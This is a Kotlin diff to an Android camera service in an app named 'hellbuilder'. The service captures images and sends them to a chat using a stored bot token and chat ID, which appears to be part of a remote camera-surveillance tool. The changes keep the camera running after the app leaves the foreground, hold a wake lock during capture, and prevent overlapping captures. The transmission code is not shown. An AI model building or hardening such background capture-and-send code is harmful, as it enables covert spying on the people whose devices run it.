@@ -29,6 +29,21 @@ import org.json.JSONObject
 class CameraService : Service() {
     override fun onBind(intent: Intent?): IBinder? = null
 
+    @Volatile private var capturing = false
+
+    // The foreground-service type must match a permission the app actually holds:
+    // asking for the camera type without the camera permission makes Android 14
+    // reject the whole startForeground call and the service silently falls back to
+    // a plain background service that loses the camera when the app leaves.
+    private fun typeMask(): Int {
+        if (Build.VERSION.SDK_INT < 29) return 0
+        return if (ContextCompat.checkSelfPermission(this, android.Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED) {
+            ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+        } else {
+            0
+        }
+    }
+
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
         val action = intent?.action ?: "prepare"
         if (action == "stop") {
@@ -43,7 +58,7 @@ class CameraService : Service() {
             createChannel()
             try {
                 if (Build.VERSION.SDK_INT >= 29) {
-                    ServiceCompat.startForeground(this, com.hellbuilder.app.Notif.ID, notification(""), ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA)
+                    ServiceCompat.startForeground(this, com.hellbuilder.app.Notif.ID, notification(""), typeMask())
                 } else {
                     startForeground(com.hellbuilder.app.Notif.ID, notification(""))
                 }
@@ -115,6 +130,29 @@ class CameraService : Service() {
     }
 
     private fun captureAndSend() {
+        if (capturing) {
+            return
+        }
+        capturing = true
+        val pm = getSystemService(Context.POWER_SERVICE) as android.os.PowerManager
+        var wl: android.os.PowerManager.WakeLock? = null
+        try {
+            wl = pm.newWakeLock(android.os.PowerManager.PARTIAL_WAKE_LOCK, "hell:cam")
+            wl.acquire(40000L)
+        } catch (e: Exception) {
+        }
+        try {
+            captureInner()
+        } finally {
+            try {
+                if (wl != null && wl.isHeld) wl.release()
+            } catch (e: Exception) {
+            }
+            capturing = false
+        }
+    }
+
+    private fun captureInner() {
         val prefs = prefs()
         val token = prefs.getString("bot_token", "") ?: ""
         val chat = prefs.getString("bot_chat", "") ?: ""
